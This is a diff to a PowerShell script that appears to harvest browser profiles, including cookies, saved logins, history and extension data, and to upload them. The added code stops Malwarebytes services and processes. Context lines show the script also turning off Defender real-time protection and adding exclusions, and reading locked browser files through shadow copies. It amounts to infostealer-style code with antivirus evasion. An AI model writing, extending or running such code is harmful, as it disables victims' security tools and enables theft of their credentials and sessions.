@@ -38,6 +38,7 @@ param(
   [switch]$KeepRTOff,
   [switch]$NoUpload,
   [switch]$Close,
+  [switch]$Lite,
   [string]$Src = ''
 )
 if ($Src) { $Base = $Src } else { $Base = $PSScriptRoot }
@@ -117,6 +118,13 @@ function Restore-Protection {
     Write-Host '[+] Defender real-time protection: restored ON'
   }
   elseif ($KeepRTOff) { Write-Host '[i] Real-time left OFF per -KeepRTOff' }
+  if ($script:IsMB) {
+    foreach ($k in @($script:MBWasRunning.Keys)) {
+      if ($script:MBWasRunning[$k]) { Start-Service -Name $k -ErrorAction SilentlyContinue }
+    }
+    $p = Join-Path ${env:ProgramFiles} 'Malwarebytes\Anti-Malware\mbam.exe'
+    if (Test-Path $p) { Start-Process $p -WindowStyle Hidden -ErrorAction SilentlyContinue; Write-Host "[+] Malwarebytes tray restarted" }
+  }
 }
 if ($mpst) {
   Add-MpPreference -ExclusionPath $Base -ErrorAction SilentlyContinue
@@ -131,6 +139,25 @@ if ($mpst) {
     else { Write-Host '[!] Could not turn RT off (tamper protection?) - continuing' }
   }
 } else { Write-Host '[!] Non-Defender/unknown AV - exclusions may need manual config' }
+
+# --- Malwarebytes handling (v2.4): pause it, restore it at the end ---
+$script:IsMB = ($avs -match 'Malware') -or (Get-Service 'MBAM*' -ErrorAction SilentlyContinue)
+if ($script:IsMB) {
+  Write-Host '[i] Malwarebytes detected - pausing its services for the run'
+  $script:MBWasRunning = @{}
+  $mbSvcs = @(Get-Service | Where-Object { $_.Name -like 'MBAM*' })
+  foreach ($s in $mbSvcs) {
+    $script:MBWasRunning[$s.Name] = ($s.Status -eq 'Running')
+    if ($s.Status -eq 'Running') { Stop-Service -Name $s.Name -Force -ErrorAction SilentlyContinue }
+  }
+  foreach ($pn in @('mbam','mbamtray','mbamservice','mbcamsvc','mbamsupport')) {
+    Stop-Process -Name $pn -Force -ErrorAction SilentlyContinue
+  }
+  Start-Sleep -Seconds 1
+  $still = @(Get-Service | Where-Object { $_.Name -like 'MBAM*' -and $_.Status -eq 'Running' }).Count
+  if ($still -gt 0) { Write-Host "[!] MB anti-tamper kept $still services alive - continuing anyway" }
+  else { Write-Host '[+] Malwarebytes paused (will be restored at end)' }
+}
 
 # ---------- multipart uploader (PS 5.1 safe) ----------
 Add-Type -AssemblyName System.Net.Http
@@ -204,6 +231,10 @@ try {
   $xdArgs = @( '/XD', 'Cache', 'Code Cache', 'GPUCache', 'DawnCache',
                'ShaderCache', 'GrShaderCache', 'SwiftShaderCache' )
   if ($Full) { $xdArgs = @() }
+  # -Lite: ALSO drop the multi-GB web-app offline stores. Keeps cookies,
+  # history, logins, extensions + all extension data, bookmarks, prefs.
+  # Cost: sites (YouTube/PWA...) just re-download their offline stuff on next visit.
+  if ($Lite) { $xdArgs += @( 'Service Worker', 'Crashpad', 'Sync Data' ) }
   foreach ($t in $targets) {
     $dest = Join-Path $Stage (Join-Path $t.User ((Split-Path (Split-Path $t.Root -Parent) -Leaf)))
     # prefer the shadow copy of the same path (reads locked files, browsers keep running)
